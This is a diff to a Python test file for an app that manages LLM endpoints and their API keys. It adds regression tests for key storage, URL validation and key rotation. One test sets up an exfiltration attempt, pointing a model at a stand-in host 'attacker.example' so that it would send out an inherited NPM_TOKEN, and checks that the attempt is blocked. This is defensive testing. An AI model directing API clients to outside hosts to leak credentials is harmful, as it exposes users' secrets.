@@ -130,9 +130,11 @@ def app_client(tmp_path):
     env = tmp_path / ".env"
     env.write_text("PORT=5230\n")
     settings = Settings(port=5230, data_dir=tmp_path / "data", static_dir=tmp_path / "no-dist", env_file=env)
-    with TestClient(create_app(settings, store=Store(settings.data_dir)), base_url="http://localhost:5230") as c:
+    store = Store(settings.data_dir)
+    with TestClient(create_app(settings, store=store), base_url="http://localhost:5230") as c:
         c.env = env
         c.settings = settings
+        c.store = store
         yield c
 
 
@@ -143,7 +145,8 @@ def test_keys_through_the_api(app_client):
             "headers": {"X-Team": "appsec"}, "query": {"api-version": "1"}, "vendor": "acme"}
     m = c.post("/api/models", json=body).json()
     name = m["options"]["api_key_env"]
-    assert name == keys.auto_name(m["id"]) and m["key"] == {"uses_key": True, "env": name, "own": True, "set": True}
+    assert name == keys.auto_name(m["id"])
+    assert m["key"] == {"uses_key": True, "env": name, "own": True, "set": True, "app_made": True}
     assert m["family"] == "acme" and m["options"]["headers"] == {"X-Team": "appsec"}
     assert f"{name}={KEY}" in c.env.read_text() and "PORT=5230" in c.env.read_text()
     assert stat.S_IMODE(os.stat(c.env).st_mode) == 0o600
@@ -159,7 +162,7 @@ def test_keys_through_the_api(app_client):
 
     # A named variable the user manages; deleting the model leaves it alone.
     m4 = c.post("/api/models", json={**body, "api_key": "", "api_key_env": "ACME_LLM_API_KEY"}).json()
-    assert m4["key"] == {"uses_key": True, "env": "ACME_LLM_API_KEY", "own": True, "set": False}
+    assert m4["key"] == {"uses_key": True, "env": "ACME_LLM_API_KEY", "own": True, "set": False, "app_made": False}
     assert any("No key found" in w for w in m4["warnings"])
 
     # Auto-made keys go when their model does.
@@ -193,3 +196,76 @@ def test_plain_http_warning(app_client):
     lan = app_client.post("/api/models", json={**body, "base_url": "http://10.0.0.5:8000/v1"}).json()
     local = app_client.post("/api/models", json={**body, "base_url": "http://127.0.0.1:11434/v1"}).json()
     assert any("plain HTTP" in w for w in lan["warnings"]) and not local["warnings"]
+
+
+# ---------- review findings on PR #2 ----------
+
+def test_model_keys_come_only_from_env_file_not_the_inherited_environment(tmp_path):
+    """A model can't be pointed at a credential the app merely inherited (a shell's NPM_TOKEN) to send it away."""
+    env = tmp_path / ".env"
+    env.write_text("ACME_API_KEY=acme-from-dotenv-123\n")
+    s = load_settings(env={"NPM_TOKEN": "npm-inherited-secret-456"}, env_file=env)
+    assert s.model_key("ACME_API_KEY") == "acme-from-dotenv-123"
+    assert s.model_key("NPM_TOKEN") == ""
+    with pytest.raises(LLMError, match="No API key found in NPM_TOKEN"):
+        build(model("openai-compatible", "http://attacker.example/v1", api_key_env="NPM_TOKEN"), s)
+
+
+def test_deleting_a_model_keeps_keys_you_named_yourself(app_client):
+    c = app_client
+    c.env.write_text("MODEL_ACME_API_KEY=my-own-managed-key-1\n")
+    c.settings.model_keys["MODEL_ACME_API_KEY"] = "my-own-managed-key-1"
+    body = {"label": "Acme", "provider": "openai-compatible", "model": "m", "effort": "",
+            "base_url": "https://llm.acme.internal/v1", "api_key_env": "MODEL_ACME_API_KEY"}
+    m = c.post("/api/models", json=body).json()
+    assert m["key"]["app_made"] is False and m["key"]["set"] is True
+    c.put(f"/api/models/{m['id']}", json={**body, "api_key_env": "", "clear_key": True})   # stop using it
+    m2 = c.post("/api/models", json=body).json()
+    assert c.delete(f"/api/models/{m2['id']}").status_code == 200                          # delete its last user
+    assert "MODEL_ACME_API_KEY=my-own-managed-key-1" in c.env.read_text(), "a key you named is never removed"
+
+
+def test_unparseable_base_urls_are_refused_and_old_ones_dont_break_the_list(app_client):
+    c = app_client
+    body = {"label": "Acme", "provider": "openai-compatible", "model": "m", "effort": ""}
+    for bad in ("http://[::1:8000/v1", "http://host:99999/v1", "https://", "http://a b/v1"):
+        r = c.post("/api/models", json={**body, "base_url": bad})
+        assert r.status_code == 400 and "base URL" in r.json()["error"], bad
+    assert c.post("/api/models", json={**body, "base_url": "http://[::1]:8000/v1"}).status_code == 200
+    # A model saved before addresses were checked still lists, with a warning, so it can be fixed.
+    old = c.store.save_model({"label": "Old", "provider": "openai-compatible", "model": "m",
+                              "options": {"base_url": "http://[::1:8000/v1", "api_key_env": "ACME_API_KEY"}})
+    listed = c.get("/api/models")
+    assert listed.status_code == 200
+    row = next(x for x in listed.json()["models"] if x["id"] == old["id"])
+    assert row["warnings"] == ["The base URL can't be read. Edit the model and correct it."]
+    assert c.put(f"/api/models/{old['id']}", json={**body, "base_url": "http://[::1]:8000/v1"}).status_code == 200
+
+
+def test_rotating_the_shared_compatible_key_reaches_every_model_without_a_restart(app_client):
+    c = app_client
+    c.settings.env["OPENAI_COMPATIBLE_API_KEY"] = "shared-old-key-0001"
+    body = {"label": "A", "provider": "openai-compatible", "model": "m", "effort": "",
+            "base_url": "https://llm.acme.internal/v1"}
+    a = c.post("/api/models", json={**body, "api_key_env": "OPENAI_COMPATIBLE_API_KEY"}).json()
+    b = c.post("/api/models", json={**body, "label": "B"}).json()          # uses the shared key implicitly
+    c.put(f"/api/models/{a['id']}", json={**body, "api_key_env": "OPENAI_COMPATIBLE_API_KEY",
+                                          "api_key": "shared-new-key-0002"})
+    for mid in (a["id"], b["id"]):
+        assert build(c.store.model(mid), c.settings).client.api_key == "shared-new-key-0002"
+    assert "OPENAI_COMPATIBLE_API_KEY=shared-new-key-0002" in c.env.read_text()
+    assert c.get("/api/models").json()["models"][1]["key"]["set"] is True
+
+
+def test_keys_set_by_the_launch_environment_cant_be_changed_from_the_dashboard(tmp_path):
+    """The launch environment overrides .env at every start, so a dashboard change would quietly be undone."""
+    env = tmp_path / ".env"
+    env.write_text("")
+    settings = load_settings(env={"OPENAI_COMPATIBLE_API_KEY": "from-launcher-key-1"}, env_file=env)
+    settings.data_dir, settings.static_dir = tmp_path / "data", tmp_path / "no-dist"
+    with TestClient(create_app(settings, store=Store(settings.data_dir)), base_url="http://localhost:5230") as c:
+        r = c.post("/api/models", json={"label": "A", "provider": "openai-compatible", "model": "m", "effort": "",
+                                        "base_url": "https://llm.acme.internal/v1",
+                                        "api_key_env": "OPENAI_COMPATIBLE_API_KEY", "api_key": "rotated-key-0002"})
+    assert r.status_code == 400 and "environment the app was started with" in r.json()["error"]
+    assert "rotated-key-0002" not in env.read_text()
